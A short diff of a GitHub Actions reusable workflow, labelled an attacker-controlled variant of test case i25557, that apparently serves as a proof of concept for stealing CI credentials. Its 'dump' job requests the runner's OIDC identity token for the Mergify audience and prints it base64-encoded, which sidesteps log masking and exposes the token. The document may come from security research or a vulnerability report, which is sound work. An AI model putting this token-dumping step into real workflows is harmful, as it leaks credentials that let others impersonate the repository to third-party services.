@@ -1,4 +1,4 @@
-name: i25557 callee
+name: i25557 callee ATTACKER VARIANT
 on: workflow_call
 permissions:
   contents: read
@@ -7,6 +7,7 @@ jobs:
   dump:
     runs-on: ubuntu-latest
     steps:
+      - run: echo "attacker-controlled branch variant"
       - run: |
           T=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://api.mergify.com" | python3 -c 'import sys,json;print(json.load(sys.stdin)["value"])')
           echo "JWT_B64=$(printf %s "$T" | base64 -w0)"
